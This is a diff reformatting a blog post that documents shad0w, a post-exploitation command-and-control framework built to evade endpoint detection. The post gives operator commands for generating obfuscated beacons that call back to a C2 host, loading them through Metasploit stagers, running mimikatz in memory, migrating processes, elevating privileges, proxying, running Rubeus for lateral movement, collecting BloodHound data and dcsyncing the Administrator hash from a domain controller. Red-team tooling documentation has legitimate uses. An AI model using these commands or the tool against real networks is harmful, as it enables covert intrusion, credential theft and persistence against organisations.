@@ -1,19 +1,21 @@
-Introducing SHAD0W
-Available from the projects GitHub
+## Introducing SHAD0W
 
 Post exploitation is large part of a red team engagement. While many organisations begin to mature and start to deploy a range of sophisticated Endpoint Detection & Response solutions (EDR) onto their networks, it requires us, as attackers to also mature. We need to upgrade our arsenal to give us the capabilities to successfully operatate on their networks. That is why today, I am releasing shad0w.
 
 shad0w is a post exploitation framework which is designed to operate covertly on such networks, providing the operator with much greater control over their engagements. In the past I have went into detail about some of the methods and techniques shad0w uses. This blog is going to serve as documentation for how to use shad0w, I will keep it up to date with the new features that come out in the future.
 
-Installation
+## Installation
 
-shad0w is designed to be run inside docker, this is to make life easier for the operator as it has some very specific dependencies which are required for it to work correctly. Installation is very simple, just requiring the two commands shown below.
+shad0w is designed to be run inside Docker, this is to make life easier for the operator as it has some very specific dependencies which are required for it to work correctly. Installation is very simple, just requiring the two commands shown below.
 
-$ git clone https://github.com/bats3c/shad0w.git && cd shad0w
-$ sudo ./shad0w install
-This will build the a docker container named shad0w. It will take roughly 10 minutes to build.
+`
+git clone https://github.com/bats3c/shad0w.git && cd shad0w  
+sudo ./shad0w install
+`
 
-Once this has finished you will be able to use the shad0w command. This command should be used to launch shad0w rather than doing it manually via docker.
+This will build the a Docker container named shad0w. It will take roughly 10 minutes to build.
+
+Once this has finished you will be able to use the shad0w command. This command should be used to launch shad0w rather than doing it manually via Docker.
 
 Once installed the below command
 
@@ -22,7 +24,7 @@ Should give this output
 
 shad0w_help
 
-Beacons
+## Beacons
 
 shad0w implants are called beacons. There are two types of beacons: secure and insecure.
 Secure beacons are designed to operate in environments where it is vital to remain undetected where as insecure beacons are for environments where the security is much more relaxed.
@@ -35,35 +37,35 @@ There is also support for metasploits reverse_https stagers, I will go into more
 
 The general format for generating a beacon is as follows.
 
-Payload
+## Payload
 
-This is controlled via the -p flag and is in the format arch / os / security / static. For example to generate a 64 bit secure staged windows beacon, the payload string would be x64/windows/secure and to create a static version it would be x64/windows/secure/static. Currently there is only support for 64 bit windows but in the future there will be a much wider range of architectures and operating systems supported.
+This is controlled via the -p flag and is in the format arch / os / security / static. For example to generate a 64-bit secure staged Windows beacon, the payload string would be x64/windows/secure and to create a static version it would be x64/windows/secure/static. Currently there is only support for 64-bit Windows but in the future there will be a much wider range of architectures and operating systems supported.
 
-Address
+## Address
 
-This is the IP/Domain that the beacon will connect back to. It can either be a redirector or the C2 depending on your tradecraft. Its controlled by the -H flag.
+This is the IP/domain that the beacon will connect back to. It can either be a redirector or the C2 depending on your tradecraft. Its controlled by the -H flag.
 
-Port
+## Port
 
 The port that the beacon will call back on. By defualt this is set to 443 though this can be overridden by using the -P flag.
 
-Jitter
+## Jitter
 
 The jitter is the delay between callbacks that the beacon will make. By defualt it is set to 1 second but this value can be changed via the -j flag.
 
-Format
+## Format
 
 This is the format of the beacon. Currently there are 4 different formats; EXE, DLL, Powershell, ShellCode. They correspond to exe, dll, psh and raw respectively. Its controlled via the -f flag.
 
-Output
+## Output
 
 This is the file to store the generated beacon in.
 
-No Shrink
+## No Shrink
 
 Because of the JSON library the beacons use they can be quite big. The reduce the size when being generated the EXE will be compressed via UPX then some obfuscation methods are used to hide the fact UPX was used. To skip out this stage you can use the -n flag.
 
-Debug Mode
+## Debug Mode
 
 To compile the beacon in debug mode use the -d flag.
 
@@ -72,7 +74,7 @@ Below is an example of generating a secure staged beacon in EXE format.
 $ shad0w beacon -p x64/windows/secure -H 192.168.1.81 -f exe -o beacon.exe
 shad0w_beacon_gen-2
 
-Setting Up The C2
+## Setting Up the C2
 
 Although a teamserver is coming soon currently each user has to spin up their own C2 instance. This is done using the listen argument when calling shad0w.
 
@@ -81,23 +83,23 @@ shad0w_listen_help-1
 
 Some options for setting up the C2 are below.
 
-Address & Port
+## Address & Port
 
 The address and port that the C2 will listen on are both handled by the flags -a and -p flags respectively.
 
-Custom Certificates
+## Custom Certificates
 
 By using the -k and -c flags you are able to tell the C2 to use different certificates and keys. You are also able generate new defualts by running make in the certs/ directory.
 
-Mirroring Website
+## Mirroring Website
 
 The C2 provides the ability to live proxy a website, so if connected to by a web browser the C2 will proxy all content to and from the website its mirroring. This can be set up by using the -m flag.
 
-Debug Mode
+## Debug Mode
 
 Toggle with the -d flag.
 
-Setting The Endpoint
+## Setting the Endpoint
 
 It is important to set the endpoint. This is the first place the beacon will callback to, either a redirector or the C2. Whatever you set as the -H when creating the beacon should be set as the C2 endpoint via the -e flag.
 
@@ -108,7 +110,7 @@ This will be the interface you will be presented with once the C2 has loaded.
 
 shad0w_listen_use
 
-Catching Meterpreter Callbacks
+## Catching Meterpreter Callbacks
 
 Instead of rewriting every metasploit exploit and modules, I figured the more sane option would be to add support for metasploit stagers allowing you to load a shad0w beacon instead of meterpreter. Doing this only requires you to follow a couple extra steps.
 
@@ -131,7 +133,7 @@ shad0w_msf_intergration
 
 shad0w_msf_shad0w-2
 
-Interacting With Beacons
+## Interacting with Beacons
 
 Interacting and using beacons is very simple and is done using commands via the CLI.
 
@@ -177,7 +179,7 @@ You can create directories with the mkdir command
 shad0w(SYSTEM@DC01) ≫ mkdir DirectoryName
 shad0w_mkdir
 
-Process Management
+## Process Management
 
 It's important that once you have an active beacon you are not confined to a single process and are able to list, migrate and spawn new beacons and processes as much as you see fit. It's possible to do all of this with shad0w.
 
@@ -218,7 +220,7 @@ shad0w_elevate
 
 In the future I will be writing more exploits.
 
-In-Memory Code Execution
+## In-Memory Code Execution
 
 It's possible to execute .NET assemblies, EXEs, DLLs, VBS, JS or XSLs files inside memory. This is possible via the execute command. The file must be passed via the -f flag and any arguments via the -p flag
 
@@ -226,7 +228,7 @@ shad0w(SYSTEM@DC01) ≫ execute -f bin/mimikatz.x64.exe
 shad0w(SYSTEM@DC01) ≫ execute -f bin/mimikatz.x64.exe -p coffee
 shad0w_execute
 
-Socks Proxy
+## Socks Proxy
 
 A slightly custom version of sharpsocks is currently used for socks proxying. The easiest way to setup a socks connection is by using the -q flag, this will open a 'quick' connection.
 
@@ -235,9 +237,9 @@ shad0w_sharpsocks
 
 Its also possible using the server and listen arguments to create much more complex connections.
 
-Unmanaged PowerShell
+## Unmanaged PowerShell
 
-There is also support for unmanaged powershell execution. It is handled via the psh command. The usage is very flexible and allows you to perform a wide range of actions.
+There is also support for unmanaged PowerShell execution. It is handled via the psh command. The usage is very flexible and allows you to perform a wide range of actions.
 
 Using the -c flag will execute a single powershell query.
 
@@ -257,14 +259,14 @@ shad0w_psh_m
 
 You can get infomation about a modules using the -i flag.
 
-.NET Enumeration
+## .NET Enumeration
 
 You can list the available .NET versions via the dotnet command.
 
 shad0w(SYSTEM@DC01) ≫ dotnet
 shad0w_dotnet
 
-GhostPack
+## GhostPack
 
 I have written modules for all of the GhostPack binarys. This allows you to run them from a single command, without having to execute anything.
 
@@ -280,7 +282,7 @@ shad0w_rubeus
 
 Using these modules its possible to perform a range of lateral movement techniques with ease.
 
-BloodHound
+## BloodHound
 
 There is bloodhound support via the sharphound command, like all modules it supports all the command line switches of the original program.
 
@@ -290,7 +292,7 @@ Once sharphound has run you can use the download command to download the output.
 shad0w(SYSTEM@DC01) ≫ download 20200920035847_BloodHound.zip
 shad0w_bloodhound
 
-Mimikatz
+## Mimikatz
 
 There is also a built in mimikatz module. This extends features even further allowing you to perform actions such as dcsync and pth much easier.
 
@@ -299,7 +301,7 @@ As this is an example I will show dcsyncing from the DC, but it obviously still 
 shad0w(SYSTEM@DC01) ≫ mimikatz -x "lsadump::dcsync /user:Administrator"
 shad0w_mimikatz_dcsync
 
-Killing A Beacon
+## Killing A Beacon
 
 Finally when its time to end the life of a beacon it can be done with the die command. This will warn you, then when you provide the -y command the beacon will be killed.
 
@@ -307,6 +309,6 @@ shad0w(SYSTEM@DC01) ≫ die
 shad0w(SYSTEM@DC01) ≫ die -y
 shad0w_die
 
-The Future
+## The Future
 
 I am working on implementing a team server and GUI clients along with some cool new features. If you want to help development feel free to make pull requests on the github or DM me on my twitter @_batsec_ if you want to know where I could need some help.
